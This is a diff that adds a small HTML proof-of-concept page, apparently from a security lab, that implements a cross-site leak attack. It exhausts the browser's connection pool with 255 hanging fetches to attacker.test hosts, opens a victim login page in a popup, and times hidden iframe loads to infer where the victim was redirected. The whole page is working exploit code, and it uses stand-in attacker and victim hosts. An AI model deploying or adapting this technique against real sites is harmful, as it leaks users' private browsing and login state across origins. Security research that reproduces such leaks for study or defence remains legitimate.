@@ -1,0 +1,122 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Lab08 Redirect Host PoC</title>
+    <style>
+      body {
+        max-width: 840px;
+        margin: 40px auto;
+        font-family: system-ui, sans-serif;
+        line-height: 1.5;
+      }
+
+      pre {
+        white-space: pre-wrap;
+        background: #f4f4f4;
+        padding: 16px;
+      }
+    </style>
+  </head>
+  <body>
+    <h1>Redirect-host connection pool PoC</h1>
+    <p>
+      This local page preserves the fixed upstream-style choreography and uses
+      only local Docker DNS names.
+    </p>
+    <button id="run" type="button">Run fixed gate</button>
+    <pre id="log">idle</pre>
+
+    <script>
+      const SOCKETLIMIT = 255;
+      const HOLDER_PATH = '/sleep1234';
+      const BLOCKER_URL = 'http://sleep1234.attacker.test/sleep1234';
+      const COMPARATOR_URL = 'http://ajjjjjjj.attacker.test/ajjjjjjj';
+      const CLOCK_URL = 'http://clock500.attacker.test/clock500';
+      const VICTIM_URL = 'http://auth.victim.test/login';
+      const HOLDERS = Array.from({ length: SOCKETLIMIT }, (_, index) => `${index}.attacker.test`);
+      const controllers = [];
+      const logNode = document.getElementById('log');
+
+      function log(line) {
+        logNode.textContent += `\n${line}`;
+      }
+
+      function sleep(ms) {
+        return new Promise((resolve) => {
+          setTimeout(resolve, ms);
+        });
+      }
+
+      function cacheBust(url) {
+        const separator = url.includes('?') ? '&' : '?';
+        return `${url}${separator}cb=${crypto.randomUUID()}`;
+      }
+
+      async function blockSocket(host) {
+        const controller = new AbortController();
+        controllers.push(controller);
+        fetch(cacheBust(`http://${host}${HOLDER_PATH}`), {
+          cache: 'no-store',
+          mode: 'no-cors',
+          signal: controller.signal
+        }).catch(() => {});
+        await sleep(0);
+      }
+
+      async function exhaustSockets() {
+        for (let index = 0; index < SOCKETLIMIT; index += 1) {
+          await blockSocket(HOLDERS[index]);
+        }
+      }
+
+      function addFrame(url) {
+        const frame = document.createElement('iframe');
+        frame.src = cacheBust(url);
+        frame.hidden = true;
+        document.body.append(frame);
+        return frame;
+      }
+
+      async function timeComparator() {
+        return new Promise((resolve) => {
+          const start = performance.now();
+          const frame = addFrame(COMPARATOR_URL);
+          frame.addEventListener('load', () => {
+            resolve(performance.now() - start);
+          }, { once: true });
+        });
+      }
+
+      async function runGate() {
+        logNode.textContent = 'starting';
+        const popup = window.open('about:blank', 'lab08-victim-popup', 'popup,width=640,height=480');
+        if (!popup) {
+          log('popup precondition failed');
+          return;
+        }
+
+        await exhaustSockets();
+        addFrame(BLOCKER_URL);
+        await sleep(50);
+        popup.location = cacheBust(VICTIM_URL);
+        await sleep(50);
+        addFrame(CLOCK_URL);
+        const result = await timeComparator();
+        const reproduced = result > 500;
+        controllers.forEach((controller) => controller.abort());
+        popup.close();
+        log(`result=${result.toFixed(2)}ms`);
+        log(`result > 500 => ${reproduced}`);
+      }
+
+      document.getElementById('run').addEventListener('click', () => {
+        runGate().catch((error) => {
+          log(`error=${error.message}`);
+          controllers.forEach((controller) => controller.abort());
+        });
+      });
+    </script>
+  </body>
+</html>
